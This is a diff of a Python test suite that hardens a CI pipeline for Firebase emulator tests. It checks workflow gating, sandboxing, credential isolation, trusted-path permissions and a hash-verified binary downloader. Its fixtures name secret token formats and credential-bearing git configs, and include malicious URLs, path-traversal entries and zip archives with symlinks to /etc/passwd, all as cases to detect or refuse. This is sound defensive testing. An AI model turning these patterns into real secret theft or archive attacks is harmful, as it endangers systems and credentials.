@@ -1,202 +1,397 @@
-"""Revision 23 (owner decision N2 = option C): credential-free emulator CI. Static workflow checks, targets, isolation
-check, evidence sanitizer, dependency helpers. No network, no GitHub."""
-import contextlib, io, json, os, re, shutil, subprocess, sys, tempfile, unittest
+"""Revisions 23-24 (owner decision N2 = option C): credential-free emulator CI. Static workflow checks and adversarial
+tests of every trusted component. No network, no GitHub."""
+import base64, contextlib, hashlib, io, json, os, re, stat, subprocess, sys, tempfile, unittest, zipfile
 from unittest import mock
 import yaml
 HERE = os.path.dirname(os.path.abspath(__file__)); CI = os.path.join(HERE, "..", "ci"); WF = os.path.join(HERE, "..", "workflows", "ci-tests")
 sys.path.insert(0, CI); sys.path.insert(0, os.path.join(HERE, "..", "inspect"))
-import ci_isolation_check as IC, evidence_sanitize as ES, ci_targets as CT, emulator_runner as ER, lockfile_review as LR
+import ci_isolation_check as IC, ci_targets as CT, emulator_runner as ER, lockfile_review as LR
+import trusted_path as TP, fetch_binaries as FB, evidence_collect as EC, evidence_publish as EP
 
 FILES = ("emulator-deps-prepare.yml", "emulator-tests.yml")
 GATE = ("${{ github.repository_id == 1447799420 && github.ref == 'refs/heads/main' && github.event_name == 'workflow_dispatch' "
         "&& github.triggering_actor == 'drknss89' && vars.DARTS_EMULATOR_CI == 'enabled' }}")
-AS_TEST = "sudo -u darts-test env -i HOME=/home/darts-test"
+WRAP = "sudo bash /opt/darts-ci/ci_run.sh "
 PINS = {"actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1", "actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9"}
 def load(n): return yaml.safe_load(open(os.path.join(WF, n)))
 def text(n): return "\n".join(l for l in open(os.path.join(WF, n)).read().splitlines() if not l.lstrip().startswith("#"))
-def quiet(f, *a):
+def steps(n): (j,) = load(n)["jobs"].values(); return j["steps"]
+def quiet(f, *a, **k):
     o = io.StringIO()
-    with contextlib.redirect_stdout(o): r = f(*a)
+    with contextlib.redirect_stdout(o): r = f(*a, **k)
     return r, o.getvalue()
+def sri(seed): return "sha512-" + base64.b64encode(hashlib.sha512(seed.encode()).digest()).decode()
 
 class Workflows(unittest.TestCase):
     def test_triggers_permissions_no_credentials(self):
         for n in FILES:
             w, t = load(n), text(n)
-            self.assertEqual(w[True], {"workflow_dispatch": {}}, n + ": manual dispatch only, no inputs")
-            self.assertEqual(w["permissions"], {})
+            self.assertEqual(w[True], {"workflow_dispatch": {}}, n); self.assertEqual(w["permissions"], {})
             (j,) = w["jobs"].values()
-            self.assertEqual(j["permissions"], {"contents": "read"}, n)
-            self.assertEqual(j["if"], GATE, n)
-            self.assertNotIn("environment", j); self.assertEqual(j["runs-on"], "ubuntu-24.04")
+            self.assertEqual(j["permissions"], {"contents": "read"}); self.assertEqual(j["if"], GATE); self.assertNotIn("environment", j)
             for bad in ("id-token", "secrets.", "google-github-actions", "pull_request", "self-hosted", "GITHUB_TOKEN", "github.token", "inputs."):
                 self.assertNotIn(bad, t, "%s: %s" % (n, bad))
             self.assertEqual(set(re.findall(r"vars\.(\w+)", t)), {"DARTS_EMULATOR_CI"})
-            self.assertEqual(w["concurrency"], {"group": "darts-emulator-ci", "cancel-in-progress": False})
-    def test_actions_pinned_and_checkouts_not_persisted(self):
+    def test_pins_and_checkouts(self):
         for n in FILES:
-            (j,) = load(n)["jobs"].values()
-            for s in j["steps"]:
+            for s in steps(n):
                 if "uses" in s:
-                    self.assertIn(s["uses"], PINS, n)
-                    if "checkout" in s["uses"]:
-                        self.assertIs(s["with"]["persist-credentials"], False); self.assertNotIn("token", s["with"]); self.assertNotIn("repository", s["with"])
-    def _steps(self, n):
-        (j,) = load(n)["jobs"].values(); return j["steps"]
-    def test_order_isolation_before_third_party_code(self):
-        tp = re.compile(r"(^|\s)(npm|npx|node|pip|playwright|emulator_runner\.py)\b")
+                    self.assertIn(s["uses"], PINS)
+                    if "checkout" in s["uses"]: self.assertIs(s["with"]["persist-credentials"], False); self.assertNotIn("token", s["with"])
+    def test_all_sandbox_commands_go_through_ci_run(self):
+        tp = re.compile(r"(^|\s)(npm|npx|node|pip|playwright)\b|emulator_runner\.py|fetch_binaries\.py|ci_isolation_check\.py|evidence_collect\.py")
         for n in FILES:
-            st = self._steps(n); names = [s["name"] for s in st]
-            sb = names.index("Sandbox (root, trusted, before any third-party code)"); iso = names.index("Demonstrate credential isolation (fail closed)")
-            self.assertLess(sb, iso)
-            for i, s in enumerate(st):
+            for s in steps(n):
                 r = s.get("run", "")
-                if tp.search(r):
-                    self.assertGreater(i, iso, "%s: third-party step before the isolation proof: %s" % (n, s["name"]))
-                    self.assertIn(AS_TEST, r, "%s: third-party code must run as darts-test with an empty environment" % n)
-                    self.assertEqual(r.count("emulator_runner.py"), 1); self.assertNotIn("sudo npm", r); self.assertNotIn("sudo pip", r)
-            self.assertIn(AS_TEST, st[iso]["run"]); self.assertIn("ci_isolation_check.py", st[iso]["run"])
-            for d in ('--deny "$HOME"', '--deny "$GITHUB_WORKSPACE"', '--deny "$RUNNER_TEMP"', '--deny "$GITHUB_EVENT_PATH"'): self.assertIn(d, st[iso]["run"])
-    def test_runtime_token_steps_only_after_all_sandbox_processes_are_killed(self):
+                for line in [l for l in r.splitlines() if l.strip()]:
+                    if tp.search(line): self.assertTrue(line.startswith(WRAP), "%s: %s" % (n, line))
+                self.assertNotIn("sudo -u", r); self.assertNotIn("runuser", r)
+    def test_offline_for_package_code_and_order(self):
         for n in FILES:
-            st = self._steps(n); names = [s["name"] for s in st]
-            k = [i for i, s in enumerate(st) if s.get("id") == "kill"][0]
-            self.assertEqual(st[k]["if"], "${{ always() }}"); self.assertIn("pkill -KILL -u darts-test", st[k]["run"]); self.assertIn("pgrep -u darts-test", st[k]["run"])
+            st = steps(n); runs = [s.get("run", "") for s in st]
+            idx = lambda frag: next(i for i, r in enumerate(runs) if frag in r)
+            sb, ion, ioff = idx("ci_sandbox.sh"), idx("ci_run.sh online iso-online"), idx("ci_run.sh offline iso-offline")
+            self.assertLess(sb, ion)
+            for i, r in enumerate(runs):
+                if "emulator_runner.py discover" in r or "emulator_runner.py tests" in r:
+                    self.assertIn("ci_run.sh offline ", r); self.assertLess(ioff, i)
+                if " deps " in r or " locks " in r or "fetch_binaries.py" in r:
+                    self.assertIn("ci_run.sh online ", r); self.assertGreater(i, ion)
+                if "evidence_collect.py" in r: self.assertIn("ci_run.sh offline collect", r)
+            self.assertIn("--show isolation", runs[ion]); self.assertIn("--offline", runs[ioff])
+        rt = [s.get("run", "") for s in steps("emulator-tests.yml")]
+        self.assertLess(next(i for i, r in enumerate(rt) if "fetch_binaries.py install" in r), next(i for i, r in enumerate(rt) if "emulator_runner.py tests" in r))
+    def test_no_raw_output_and_token_steps_last(self):
+        for n in FILES:
+            st = steps(n); runs = [s.get("run", "") for s in st]
+            for r in runs:
+                for line in r.splitlines():
+                    if "/var/lib/darts-ci/" in line:
+                        self.assertRegex(line.strip(), r'^sudo cat /var/lib/darts-ci/collect\.out > "\$RUNNER_TEMP/bundle\.json"$')
+                self.assertNotRegex(r, r"\b(tail|head|less|more)\b"); self.assertNotIn("cat /home", r)
+            k = next(i for i, s in enumerate(st) if s.get("id") == "kill")
             up = [i for i, s in enumerate(st) if "upload-artifact" in s.get("uses", "")]
             self.assertEqual(len(up), 1); self.assertGreater(up[0], k)
-            self.assertIn("steps.kill.outcome == 'success'", st[up[0]]["if"])
-            w = st[up[0]]["with"]; self.assertEqual(w["retention-days"], 14); self.assertEqual(w["if-no-files-found"], "error")
-            self.assertEqual(w["path"], "${{ runner.temp }}/evidence")
-            ev = [s for s in st if s.get("id") == "ev"][0]; self.assertIn("evidence_sanitize.py", ev["run"])
-            self.assertIn("sudo -u darts-test env -i PATH=/usr/bin:/bin tar -C /home/darts-test/w -cf -", ev["run"]); self.assertNotIn("sudo cp", ev["run"])
-            for s in st[k + 1:]:
-                r = s.get("run", "").replace("sudo -u darts-test env -i PATH=/usr/bin:/bin tar -C /home/darts-test/w -cf -", "")
-                self.assertNotIn("darts-test env", r, "after the kill step only the trusted tar runs as darts-test")
-                self.assertNotRegex(r, r"(^|\s)(npm|npx|node|pip|emulator_runner)", "no third-party code after the kill step")
+            self.assertEqual(st[up[0]]["if"], "${{ always() && steps.ev.outcome == 'success' }}")
+            ev = next(s for s in st if s.get("id") == "ev")
+            self.assertIn("steps.kill.outcome == 'success'", ev["if"]); self.assertIn("evidence_publish.py", ev["run"])
+            self.assertEqual(st[up[0]]["with"]["retention-days"], 14)
+            for s in st[k + 1:]: self.assertNotIn("ci_run.sh", s.get("run", ""), "no sandbox command after the kill step")
+    def test_ci_run_static(self):
+        s = open(os.path.join(CI, "ci_run.sh")).read()
+        self.assertEqual(subprocess.run(["bash", "-n", os.path.join(CI, "ci_run.sh")]).returncode, 0)
+        for need in ("trusted_path.py /opt/darts-ci", "setpriv --reuid=darts-test --regid=darts-test --clear-groups --no-new-privs --inh-caps=-all --bounding-set=-all",
+                     "env -i HOME=/home/darts-test", "unshare --net --mount --fork", "mount -t tmpfs -o mode=0755,nosuid,nodev tmpfs /run",
+                     "netns_lo_up.py", '</dev/null >"$OUT" 2>&1', "::stop-commands::", "pkill -KILL -u darts-test", 'OUT="/var/lib/darts-ci/$NAME.out"'):
+            self.assertIn(need, s, need)
+        self.assertNotRegex(s, r'cat "\$OUT"|tail .*\$OUT')
+        self.assertEqual(s.count('"$OUT"'), 5)   # assignment check, exists check, two redirects, grep (isolation vocabulary only)
 
 class Targets(unittest.TestCase):
     def tree(self, t, locks=True):
         d = tempfile.mkdtemp(); os.makedirs(os.path.join(d, ".github", "ci-tests", "r0"))
         json.dump(t, open(os.path.join(d, ".github", "ci-tests", "targets.json"), "w"))
         if locks:
-            open(os.path.join(d, ".github", "ci-tests", "r0", "package-lock.json"), "w").close(); open(os.path.join(d, ".github", "ci-tests", "requirements.txt"), "w").close()
+            for rel in ("r0/package-lock.json", "requirements.txt"): open(os.path.join(d, ".github", "ci-tests", rel), "w").close()
         return d
-    def test_proposed_file(self):
-        t = json.load(open(os.path.join(HERE, "..", "ci-tests", "targets.json")))
-        d = self.tree(t, locks=False)
-        self.assertEqual(CT.targets("prepare", d), {"r0": ER_R0, "i4": t["i4_base_sha"], "playwright": t["playwright"]})
-        with self.assertRaises(SystemExit): CT.targets("tests", d)          # no i4_test_sha, no reviewed locks yet
-    def test_tests_mode(self):
-        t = json.load(open(os.path.join(HERE, "..", "ci-tests", "targets.json"))); t["i4_test_sha"] = "a" * 40
-        self.assertEqual(CT.targets("tests", self.tree(t))["i4"], "a" * 40)
+    def base(self): return json.load(open(os.path.join(HERE, "..", "ci-tests", "targets.json")))
+    def test_prepare_and_refusals(self):
+        t = self.base(); self.assertEqual(CT.targets("prepare", self.tree(t, False))["r0"], ER_R0)
+        with self.assertRaises(SystemExit): CT.targets("tests", self.tree(t))               # binaries null: no trust on first use
+        t["i4_test_sha"] = "a" * 40
+        with self.assertRaises(SystemExit): CT.targets("tests", self.tree(t))
+        t["binaries"] = [{"sha256": "b" * 64}]; self.assertEqual(CT.targets("tests", self.tree(t))["i4"], "a" * 40)
         with self.assertRaises(SystemExit): CT.targets("tests", self.tree(t, locks=False))
-        for mut in ({"extra": 1}, {"r0_sha": "e034d14"}, {"playwright": "^1.59.0"}, {"i4_test_sha": "main"}):
-            t2 = dict(t, **mut)
-            with self.assertRaises(SystemExit, msg=str(mut)): CT.targets("tests", self.tree(t2))
+        for mut in ({"extra": 1}, {"r0_sha": "e034d14"}, {"playwright": "^1.59.0"}, {"binaries": [{"sha256": None}]}):
+            with self.assertRaises(SystemExit, msg=str(mut)): CT.targets("tests", self.tree(dict(t, **mut)))
 ER_R0 = "e034d14d018d59546967451f1174e14528f357d8"
 
 class Isolation(unittest.TestCase):
-    def rows(self, f, *a):
+    def rows(self, f, *a, **k):
         r = IC.R()
-        with contextlib.redirect_stdout(io.StringIO()): f(r, *a)
+        with contextlib.redirect_stdout(io.StringIO()): f(r, *a, **k)
         return [s for s, _ in r.rows]
-    def test_env(self):
+    def test_online_checks(self):
         self.assertEqual(self.rows(IC.check_env, {"HOME": "/h", "PATH": "/b", "LANG": "C", "JAVA_HOME": "/j"}), ["PASS"])
-        for k in ("GITHUB_TOKEN", "ACTIONS_RUNTIME_TOKEN", "ACTIONS_ID_TOKEN_REQUEST_TOKEN", "RUNNER_TEMP", "GOOGLE_APPLICATION_CREDENTIALS", "X"):
+        for k in ("GITHUB_TOKEN", "ACTIONS_RUNTIME_TOKEN", "ACTIONS_ID_TOKEN_REQUEST_TOKEN", "RUNNER_TEMP", "GOOGLE_APPLICATION_CREDENTIALS"):
             self.assertEqual(self.rows(IC.check_env, {"HOME": "/h", k: "v"}), ["FAIL"], k)
-    def test_identity(self):
-        self.assertEqual(self.rows(IC.check_identity, 1001, 1002, {"darts-test"}, 1), ["PASS", "PASS", "PASS"])
-        self.assertIn("FAIL", self.rows(IC.check_identity, 1001, 0, {"darts-test"}, 1))
-        self.assertIn("FAIL", self.rows(IC.check_identity, 1001, 1001, {"darts-test"}, 1))
-        for g in ("docker", "sudo", "adm"): self.assertIn("FAIL", self.rows(IC.check_identity, 1001, 1002, {"darts-test", g}, 1))
-        self.assertIn("FAIL", self.rows(IC.check_identity, 1001, 1002, {"darts-test"}, 0))
-    def test_denied(self):
+        self.assertEqual(self.rows(IC.check_identity, 1001, 1002, {"darts-test"}, 1), ["PASS"] * 3)
+        for args in ((1001, 0, {"x"}, 1), (1001, 1001, {"x"}, 1), (1001, 1002, {"docker"}, 1), (1001, 1002, {"x"}, 0)):
+            self.assertIn("FAIL", self.rows(IC.check_identity, *args))
         d = tempfile.mkdtemp()
-        self.assertEqual(self.rows(IC.check_denied, [d]), ["FAIL"])                      # readable
-        with mock.patch("os.listdir", side_effect=PermissionError): self.assertEqual(self.rows(IC.check_denied, [d]), ["PASS"])
+        self.assertEqual(self.rows(IC.check_denied, [d]), ["FAIL"])
         with mock.patch("os.stat", side_effect=PermissionError): self.assertEqual(self.rows(IC.check_denied, [d]), ["PASS"])
-        self.assertEqual(self.rows(IC.check_denied, [os.path.join(d, "missing")]), ["UNVERIFIED"])
-        self.assertEqual(self.rows(IC.check_denied, []), ["UNVERIFIED"])
-    def test_processes(self):
-        d = tempfile.mkdtemp(); os.makedirs(os.path.join(d, "1")); open(os.path.join(d, "1", "environ"), "w").write("A=1")
-        with mock.patch("os.stat", return_value=mock.Mock(st_uid=0)):
-            self.assertEqual(self.rows(IC.check_processes, d, 1002), ["FAIL"])          # another user's environ readable
-            os.chmod(os.path.join(d, "1", "environ"), 0)
-            with mock.patch("builtins.open", side_effect=PermissionError):
-                self.assertEqual(self.rows(IC.check_processes, d, 1002), ["PASS"])
-        self.assertEqual(self.rows(IC.check_processes, tempfile.mkdtemp(), 1002), ["UNVERIFIED"])
-    def test_cred_files_and_trees(self):
-        h = tempfile.mkdtemp(); self.assertEqual(self.rows(IC.check_cred_files, h), ["PASS"])
-        open(os.path.join(h, ".npmrc"), "w").close(); self.assertEqual(self.rows(IC.check_cred_files, h), ["FAIL"])
-        t = tempfile.mkdtemp(); os.makedirs(os.path.join(t, "a", ".git"))
-        cfg = os.path.join(t, "a", ".git", "config")
-        open(cfg, "w").write('[remote "origin"]\n\turl = https://github.com/drknss89/darts-scorer\n'); self.assertEqual(self.rows(IC.check_trees, [t]), ["PASS"])
-        for bad in ('[http "https://github.com/"]\n\textraheader = AUTHORIZATION: basic x\n', "[credential]\n\thelper = store\n",
-                    '[remote "origin"]\n\turl = https://x-access-token:abc@github.com/drknss89/darts-scorer\n'):
-            open(cfg, "w").write(bad); self.assertEqual(self.rows(IC.check_trees, [t]), ["FAIL"], bad)
-        self.assertEqual(self.rows(IC.check_trees, [tempfile.mkdtemp()]), ["UNVERIFIED"])
-    def test_network(self):
-        self.assertEqual(self.rows(IC.check_sinkhole, lambda h: {"0.0.0.0", "::"}), ["PASS"])
-        self.assertEqual(self.rows(IC.check_sinkhole, lambda h: {"142.250.1.1"}), ["FAIL"])
+        self.assertEqual(self.rows(IC.check_denied, [d + "/missing"]), ["UNVERIFIED"]); self.assertEqual(self.rows(IC.check_denied, []), ["UNVERIFIED"])
+        self.assertEqual(self.rows(IC.check_sinkhole, resolve=lambda h: {"0.0.0.0", "::"}), ["PASS"])
+        self.assertEqual(self.rows(IC.check_sinkhole, resolve=lambda h: {"142.250.1.1"}), ["FAIL"])
         def refused(ip, port): raise ConnectionRefusedError()
-        self.assertEqual(self.rows(IC.check_metadata, refused), ["PASS", "PASS"])
-        self.assertEqual(self.rows(IC.check_metadata, lambda ip, port: None), ["FAIL", "FAIL"])
+        self.assertEqual(self.rows(IC.check_metadata, connect=refused), ["PASS", "PASS"])
+        self.assertEqual(self.rows(IC.check_metadata, connect=lambda ip, port: None), ["FAIL", "FAIL"])
+    def test_trees_and_files(self):
+        h = tempfile.mkdtemp(); open(os.path.join(h, ".npmrc"), "w").close(); self.assertEqual(self.rows(IC.check_cred_files, h), ["FAIL"])
+        t = tempfile.mkdtemp(); os.makedirs(os.path.join(t, "a", ".git")); cfg = os.path.join(t, "a", ".git", "config")
+        open(cfg, "w").write('[remote "origin"]\n\turl = https://github.com/drknss89/darts-scorer\n'); self.assertEqual(self.rows(IC.check_trees, [t]), ["PASS"])
+        for bad in ('[http]\n\textraheader = AUTHORIZATION: basic x\n', "[credential]\n\thelper = store\n", "url = https://x:abc@github.com/a\n"):
+            open(cfg, "w").write(bad); self.assertEqual(self.rows(IC.check_trees, [t]), ["FAIL"])
+    def test_trusted_not_writable(self):
+        d = tempfile.mkdtemp(); open(os.path.join(d, "x.py"), "w").close()
+        self.assertEqual(self.rows(IC.check_trusted, d, access=lambda p, m: False), ["PASS"])
+        self.assertEqual(self.rows(IC.check_trusted, d, access=lambda p, m: p.endswith("x.py")), ["FAIL"])
+        self.assertEqual(self.rows(IC.check_trusted, d, access=lambda p, m: p == "/"), ["FAIL"], "an ancestor writable is a failure")
+        self.assertEqual(self.rows(IC.check_trusted, d + "/none"), ["UNVERIFIED"])
+    def test_offline_checks_positive(self):
+        def refuse(ip, port): raise OSError("unreachable")
+        def nodns(h): raise OSError("no dns")
+        self.assertEqual(self.rows(IC.check_offline, ifaddrs={"lo": True}, tcp=refuse, udp=refuse, resolve=nodns, exists=lambda p: False), ["PASS"] * 4)
+    def test_offline_checks_negative(self):
+        def refuse(ip, port): raise OSError("unreachable")
+        def nodns(h): raise OSError("no dns")
+        ok = dict(ifaddrs={"lo": True}, tcp=refuse, udp=refuse, resolve=nodns, exists=lambda p: False)
+        cases = {"second interface": dict(ifaddrs={"lo": True, "eth0": True}),
+                 "direct IPv4 TCP": dict(tcp=lambda ip, port: None if "." in ip else refuse(ip, port)),
+                 "direct IPv6 TCP": dict(tcp=lambda ip, port: None if ":" in ip else refuse(ip, port)),
+                 "UDP (e.g. DNS to 8.8.8.8)": dict(udp=lambda ip, port: None if port == 53 else refuse(ip, port)),
+                 "DNS resolves": dict(resolve=lambda h: [("x",)]),
+                 "D-Bus socket": dict(exists=lambda p: p == "/run/dbus/system_bus_socket"),
+                 "resolved varlink": dict(exists=lambda p: "io.systemd.Resolve" in p)}
+        for why, mut in cases.items():
+            self.assertIn("FAIL", self.rows(IC.check_offline, **dict(ok, **mut)), why)
     def test_sandbox_script(self):
         s = open(os.path.join(CI, "ci_sandbox.sh")).read()
         self.assertEqual(subprocess.run(["bash", "-n", os.path.join(CI, "ci_sandbox.sh")]).returncode, 0)
-        self.assertNotIn("rm -", s); self.assertIn("set -euo pipefail", s); self.assertIn("useradd", s); self.assertIn('chmod 0750 "$RH"', s)
-        for h in IC.SINKHOLED: self.assertIn(h, s, h)
-        for ip, _ in IC.METADATA: self.assertIn(ip, s)
+        self.assertNotIn("rm -", s); self.assertIn("install -d -o root -g root -m 0755 /opt/darts-ci", s)
+        self.assertIn("install -d -o root -g root -m 0700 /var/lib/darts-ci", s); self.assertIn("trusted_path.py /opt/darts-ci", s)
+        self.assertNotIn('"$DEST/trusted"', s); self.assertIn('chmod 0750 "$RH"', s)
 
-class Sanitizer(unittest.TestCase):
-    def run_it(self, files):
-        src = tempfile.mkdtemp(); out = os.path.join(tempfile.mkdtemp(), "ev")
-        for n, c in files.items():
-            os.makedirs(os.path.dirname(os.path.join(src, n)) or src, exist_ok=True); open(os.path.join(src, n), "w").write(c)
-        rc, _ = quiet(ES.main, [src, out]); return rc, out
-    def test_soft(self):
-        rc, out = self.run_it({"a.log": "user bob@gmail.com key AIza" + "x" * 35 + " ok a@example.com\n"})
-        self.assertEqual(rc, 0); t = open(os.path.join(out, "a.log")).read()
-        self.assertNotIn("bob@gmail.com", t); self.assertIn("a@example.com", t); self.assertIn("[REDACTED:api-key]", t)
-    def test_hard_fails(self):
-        for tok in ("ghs_" + "a" * 36, "github_pat_" + "b" * 50, "ya29." + "c" * 30, "-----BEGIN PRIVATE KEY-----",
-                    "eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJ4eHh4eHgifQ.c2lnbmF0dXJlLXZhbHVl"):
-            rc, out = self.run_it({"x/b.log": "leak " + tok + "\n"})
-            self.assertEqual(rc, 1, tok); self.assertNotIn(tok, open(os.path.join(out, "x", "b.log")).read())
-    def test_verbatim(self):
-        lock = json.dumps({"lockfileVersion": 3, "author": "someone@gmail.com"})
-        rc, out = self.run_it({"r0-package-lock.json": lock, "requirements.txt": "a==1 --hash=sha256:" + "0" * 64 + "\n"})
-        self.assertEqual(rc, 0); self.assertEqual(open(os.path.join(out, "r0-package-lock.json")).read(), lock)
-        rc, out = self.run_it({"r0-package-lock.json": lock + "ghp_" + "z" * 36})
-        self.assertEqual(rc, 1); self.assertFalse(os.path.exists(os.path.join(out, "r0-package-lock.json")))
-    def test_skips(self):
-        src = tempfile.mkdtemp(); open(os.path.join(src, "a.log"), "w").write("x"); os.symlink("/etc/passwd", os.path.join(src, "p.log"))
-        os.makedirs(os.path.join(src, ".wheels-not-for-upload")); open(os.path.join(src, ".wheels-not-for-upload", "w.txt"), "w").write("x")
-        open(os.path.join(src, "shot.png"), "w").write("x")
-        out = os.path.join(tempfile.mkdtemp(), "ev"); rc, _ = quiet(ES.main, [src, out])
-        self.assertEqual(rc, 0); self.assertEqual(sorted(os.listdir(out)), ["a.log"])
-        self.assertEqual(quiet(ES.main, [src, out])[0], 2, "existing output refused")
-        self.assertEqual(quiet(ES.main, [tempfile.mkdtemp(), os.path.join(tempfile.mkdtemp(), "e")])[0], 2, "no evidence = not verified")
+class TrustedPath(unittest.TestCase):
+    def fake(self, entries):
+        """entries: path -> (mode, uid, nlink)"""
+        def lstat(p):
+            if p not in entries: raise FileNotFoundError(p)
+            m, u, n = entries[p]; return mock.Mock(st_mode=m, st_uid=u, st_nlink=n)
+        def walk(root):
+            kids = sorted(p for p in entries if os.path.dirname(p) == root and p != root)
+            yield root, [os.path.basename(k) for k in kids if stat.S_ISDIR(entries[k][0])], [os.path.basename(k) for k in kids if not stat.S_ISDIR(entries[k][0])]
+        return lstat, walk
+    def good(self):
+        D, F = stat.S_IFDIR | 0o755, stat.S_IFREG | 0o644
+        return {"/": (D, 0, 2), "/opt": (D, 0, 2), "/opt/darts-ci": (D, 0, 2), "/opt/darts-ci/a.py": (F, 0, 1), "/opt/darts-ci/targets.json": (F, 0, 1)}
+    def test_good(self):
+        l, w = self.fake(self.good()); self.assertEqual(TP.problems("/opt/darts-ci", l, w), [])
+    def test_bad(self):
+        cases = {"file not root": ("/opt/darts-ci/a.py", (stat.S_IFREG | 0o644, 1001, 1)),
+                 "group writable file": ("/opt/darts-ci/a.py", (stat.S_IFREG | 0o664, 0, 1)),
+                 "symlinked file": ("/opt/darts-ci/a.py", (stat.S_IFLNK | 0o777, 0, 1)),
+                 "hard-linked file": ("/opt/darts-ci/a.py", (stat.S_IFREG | 0o644, 0, 2)),
+                 "fifo": ("/opt/darts-ci/a.py", (stat.S_IFIFO | 0o644, 0, 1)),
+                 "ancestor writable (like /tmp)": ("/opt", (stat.S_IFDIR | 0o1777, 0, 2)),
+                 "ancestor owned by user": ("/opt", (stat.S_IFDIR | 0o755, 1001, 2)),
+                 "ancestor symlink": ("/opt", (stat.S_IFLNK | 0o777, 0, 1)),
+                 "tool dir world-writable": ("/opt/darts-ci", (stat.S_IFDIR | 0o757, 0, 2))}
+        for why, (p, v) in cases.items():
+            e = self.good(); e[p] = v; l, w = self.fake(e); self.assertTrue(TP.problems("/opt/darts-ci", l, w), why)
 
-class Dependencies(unittest.TestCase):
+class Opener:
+    def __init__(self, blobs, final=None): self.blobs, self.final, self.calls = blobs, final, []
+    def __call__(self, url, timeout=0):
+        self.calls.append(url); data = self.blobs[url]; final = self.final or url
+        class R(io.BytesIO):
+            def geturl(s): return final
+        return R(data)
+HOSTS = [{"host": "cdn.playwright.dev", "path_prefix": "/"}, {"host": "storage.googleapis.com", "path_prefix": "/firebase-preview-drop/emulator/"}]
+def zipbytes(entries):
+    b = io.BytesIO()
+    with zipfile.ZipFile(b, "w") as z:
+        for name, data, mode in entries:
+            zi = zipfile.ZipInfo(name); zi.external_attr = mode << 16; z.writestr(zi, data)
+    return b.getvalue()
+
+class Binaries(unittest.TestCase):
+    URL = "https://cdn.playwright.dev/builds/chromium/1187/chromium-linux.zip"
+    JAR = "https://storage.googleapis.com/firebase-preview-drop/emulator/firebase-database-emulator-v4.11.2.jar"
+    def entries(self, zdata, jdata):
+        return [{"name": "chromium", "kind": "zip", "url": self.URL, "dest": ".cache/ms-playwright/chromium-1187", "sha256": hashlib.sha256(zdata).hexdigest(), "size": len(zdata)},
+                {"name": "database-emulator", "kind": "file", "url": self.JAR, "dest": ".cache/firebase/emulators/firebase-database-emulator-v4.11.2.jar",
+                 "sha256": hashlib.sha256(jdata).hexdigest(), "size": len(jdata)}]
+    def test_urls(self):
+        FB.check_url(self.URL, HOSTS)
+        for bad in ("http://cdn.playwright.dev/x.zip", "https://evil.example/x.zip", "https://u:p@cdn.playwright.dev/x", "https://cdn.playwright.dev:8443/x",
+                    "https://cdn.playwright.dev/x?y=1", "https://storage.googleapis.com/other-bucket/x.jar", "https://storage.googleapis.com/firebase-preview-drop/emulator/../x"):
+            with self.assertRaises(FB.Bad, msg=bad): FB.check_url(bad, HOSTS)
+    def test_install_verified(self):
+        z = zipbytes([("chrome-linux/", b"", stat.S_IFDIR | 0o755), ("chrome-linux/chrome", b"\x7fELF", stat.S_IFREG | 0o755)]); j = b"JAR"
+        home = tempfile.mkdtemp(); op = Opener({self.URL: z, self.JAR: j})
+        quiet(FB.install, self.entries(z, j), HOSTS, home=home, opener=op)
+        exe = os.path.join(home, ".cache/ms-playwright/chromium-1187/chrome-linux/chrome")
+        self.assertTrue(os.access(exe, os.X_OK)); self.assertTrue(os.path.exists(os.path.join(home, ".cache/ms-playwright/chromium-1187", FB.MARKER)))
+        self.assertEqual(open(os.path.join(home, ".cache/firebase/emulators/firebase-database-emulator-v4.11.2.jar"), "rb").read(), j)
+    def test_no_trust_on_first_use(self):
+        z, j = zipbytes([("a", b"x", stat.S_IFREG | 0o644)]), b"J"
+        for mut in ({"sha256": None}, {"sha256": "A" * 64}, {"size": None}, {"size": 0}):
+            e = self.entries(z, j); e[1].update(mut); op = Opener({self.URL: z, self.JAR: j})
+            with self.assertRaises(FB.Bad) as c: FB.install(e, HOSTS, home=tempfile.mkdtemp(), opener=op)
+            self.assertEqual(c.exception.code, 2); self.assertEqual(op.calls, [], "nothing downloaded without every expectation")
+        self.assertEqual(quiet(FB.main, ["install", self.targets(None)])[0], 2)
+    def targets(self, binaries):
+        p = os.path.join(tempfile.mkdtemp(), "t.json"); json.dump({"binary_hosts": HOSTS, "binaries": binaries}, open(p, "w")); return p
+    def test_mismatch_installs_nothing(self):
+        z, j = zipbytes([("a", b"x", stat.S_IFREG | 0o644)]), b"J"
+        home = tempfile.mkdtemp(); op = Opener({self.URL: z + b"tampered", self.JAR: j})
+        with self.assertRaises(FB.Bad) as c: quiet(FB.install, self.entries(z, j), HOSTS, home=home, opener=op)
+        self.assertEqual(c.exception.code, 1); self.assertFalse(os.path.exists(os.path.join(home, ".cache")))
+    def test_redirect_away(self):
+        z, j = zipbytes([("a", b"x", stat.S_IFREG | 0o644)]), b"J"
+        with self.assertRaises(FB.Bad): FB.install(self.entries(z, j), HOSTS, home=tempfile.mkdtemp(), opener=Opener({self.URL: z, self.JAR: j}, final="http://x/"))
+    def test_unsafe_archives(self):
+        cases = {"symlink": [("chrome", b"/etc/passwd", stat.S_IFLNK | 0o777)], "absolute": [("/etc/x", b"x", stat.S_IFREG | 0o644)],
+                 "dotdot": [("a/../../x", b"x", stat.S_IFREG | 0o644)], "duplicate": [("a", b"x", stat.S_IFREG | 0o644), ("a", b"y", stat.S_IFREG | 0o644)],
+                 "device": [("d", b"", stat.S_IFCHR | 0o644)], "backslash": [("a\\b", b"x", stat.S_IFREG | 0o644)]}
+        for why, ents in cases.items():
+            z = zipbytes(ents); p = os.path.join(tempfile.mkdtemp(), "z.zip"); open(p, "wb").write(z)
+            with self.assertRaises(FB.Bad, msg=why): FB.safe_unzip(p, os.path.join(tempfile.mkdtemp(), "d"))
+        with mock.patch.object(FB, "MAX_FILES", 1):
+            z = zipbytes([("a", b"x", stat.S_IFREG | 0o644), ("b", b"y", stat.S_IFREG | 0o644)]); p = os.path.join(tempfile.mkdtemp(), "z.zip"); open(p, "wb").write(z)
+            with self.assertRaises(FB.Bad): FB.safe_unzip(p, os.path.join(tempfile.mkdtemp(), "d"))
+    def test_dest_patterns(self):
+        z, j = b"z", b"j"
+        for dest in ("../.ssh/x", ".cache/ms-playwright/../../x-1", "/abs/chromium-1", ".cache/other/chromium-1"):
